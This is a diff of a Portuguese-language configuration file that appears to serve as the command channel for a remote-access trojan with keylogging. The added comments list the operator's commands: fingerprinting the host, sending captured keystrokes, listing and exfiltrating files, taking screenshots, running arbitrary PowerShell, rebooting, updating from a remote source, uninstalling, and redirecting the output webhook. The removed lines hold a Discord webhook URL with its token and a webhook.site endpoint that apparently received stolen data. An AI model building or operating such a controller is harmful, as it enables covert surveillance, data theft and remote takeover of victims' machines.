@@ -1,10 +1,50 @@
-versao=1
-ativo=1
-hora_inicio=0
-hora_fim=0
-intervalo=20
-max_envios=0
-dedupe=0
-destruir=0
-endpoint=https://discord.com/api/webhooks/1573106539567251646/wldqSXA_RqT98UqzVS_QDAGtllmCWumlErdWXD9cIOp1hcS5I2BA4DXe54cey0XJJxpB
-endpoint2=https://webhook.site/dbe0c345-1848-466b-b6c6-dc4c5640423e
+# =========================================================
+#  CONTROLADOR. Metes 1 e fazes commit. Corre UMA vez.
+#  Para repetir, muda outra coisa (ex: acrescenta #2 no fim).
+#  Tudo em minusculas. Repoe a 0 quando acabares.
+# =========================================================
+#
+# --- IDENTIFICACAO ---
+# who=1 ....... devolve host, utilizador, IP, SO, uptime
+# info=1 ...... igual ao who
+# hb=1 / hb=0 . heartbeat a cada 20 min (estado, deixa a 1)
+#
+# --- KEYLOG ---
+# log=1 / log=0   liga/desliga a captura (estado, deixa a 1)
+# live=0 / live=1 0 = so envia em eventos | 1 = envia a cada 30s
+# dump=1 ......... envia ja o que esta pendente
+#
+# --- FICHEIROS ---
+# ls=1 ......... lista uma pasta (preenche ls_path)
+# get=1 ........ envia um ficheiro (preenche get_path)
+# shot=1 ....... captura de ecra
+#
+# --- SISTEMA ---
+# sh=1 ......... executa PowerShell (preenche sh_cmd)
+# reboot=1 ..... reinicia a maquina
+# sleep=1 ...... suspende a maquina
+# update=1 ..... descarrega versao nova e reinicia
+# uninstall=1 .. apaga tudo
+# webhook=1 .... muda o destino (preenche webhook_url)
+#
+# --- VALORES ---
+ls_path=
+get_path=
+sh_cmd=
+webhook_url=
+
+who=0
+info=0
+dump=0
+ls=0
+get=0
+shot=0
+sh=0
+reboot=0
+sleep=0
+update=0
+uninstall=0
+webhook=0
+log=1
+live=0
+hb=1
